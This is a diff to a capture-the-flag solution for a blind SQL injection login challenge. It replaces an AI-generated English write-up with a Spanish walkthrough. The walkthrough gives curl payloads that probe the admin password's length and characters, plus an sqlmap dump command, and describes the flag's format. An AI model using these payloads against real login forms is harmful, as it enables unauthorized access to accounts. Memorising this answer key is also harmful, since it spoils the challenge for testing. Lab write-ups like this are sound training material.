@@ -1,68 +1,42 @@
-# Writeup: Blind SQLi
+# Solución: Blind SQLi
 
-> Generado automáticamente por IA — verificar antes de usar
+## Vector de ataque
 
-## Vector de Ataque
+El formulario de login (`POST /`) construye su consulta SQL concatenando `username` y `password`. Los
+errores de SQL no se muestran y la página solo dice `Login successful!` (200) o `Invalid username or
+password.` (401): es una inyección SQL ciega booleana. La contraseña del administrador es la flag.
 
-Blind SQL injection via the login form.
+## Herramientas
 
-## Herramientas Necesarias
-
-- `sqlmap`
-- `curl`
+- `curl`, un script corto (Python con `requests`) o `sqlmap`
 
 ## Pasos
 
-### Reconnaissance
-
-Identify the login form and the potential SQL injection vulnerability.
+### 1. Confirmar la inyección
 
 ```bash
-curl http://target:80/
+curl -s -d "username=admin'--&password=x" http://OBJETIVO/        # Login successful!
+curl -s -d "username=admin' AND 1=2--&password=x" http://OBJETIVO/ # Invalid ...
 ```
 
-### Exploitation
-
-Use sqlmap to extract the password from the database.
+### 2. Hacer preguntas de sí o no sobre la contraseña
 
 ```bash
-sqlmap -u http://target:80/ --data="username=admin&password=payload" --batch --dbms=sqlite
+# Longitud
+curl -s -d "username=admin' AND length(password)>20--&password=x" http://OBJETIVO/
+# Carácter i (búsqueda binaria sobre su código)
+curl -s -d "username=admin' AND unicode(substr(password,1,1))>64--&password=x" http://OBJETIVO/
 ```
 
-### Flag_capture
-
-Use the extracted password to log in and capture the flag.
+Repite para cada posición (unas 7 peticiones por carácter con búsqueda binaria) o deja que lo haga una
+herramienta:
 
 ```bash
-curl -X POST -d "username=admin&password=extracted_password" http://target:80/
+sqlmap -u http://OBJETIVO/ --data "username=admin&password=x" -p username --technique=B \
+       --dbms=sqlite -T users -C password --dump --batch
 ```
 
-## CVEs Relacionados
+## La flag
 
-- CVE-2022-23818
-
-## Flag
-
-`CTF{Bl1nd_SQl_1nj3ct10n}`
-
-## Writeup Detallado
-
-# Writeup: Blind SQLi
-## Introduction
-This challenge involves a blind SQL injection vulnerability in a web application. The goal is to extract the admin's password from the database and use it to log in and capture the flag.
-## Reconnaissance
-The first step is to identify the login form and the potential SQL injection vulnerability. We can do this by sending a GET request to the target URL and analyzing the response.
-```bash
-curl http://target:80/
-```
-## Exploitation
-Once we have identified the potential vulnerability, we can use sqlmap to extract the password from the database. We will use the `--data` option to specify the login form data and the `--batch` option to run sqlmap in batch mode.
-```bash
-sqlmap -u http://target:80/ --data="username=admin&password=payload" --batch --dbms=sqlite
-```
-## Flag Capture
-After extracting the password, we can use it to log in and capture the flag. We will send a POST request to the target URL with the extracted password.
-```bash
-curl -X POST -d "username=admin&password=extracted_password" http://target:80/
-```
-By following these steps, we can successfully exploit the blind SQL injection vulnerability and capture the flag.
+Es la contraseña del administrador. Se genera para cada instancia del reto, así que tiene la forma
+`CTF{Bl1nd_SQl_1nj3ct10n_<16 caracteres hexadecimales>}` y es distinta de la de otros jugadores.
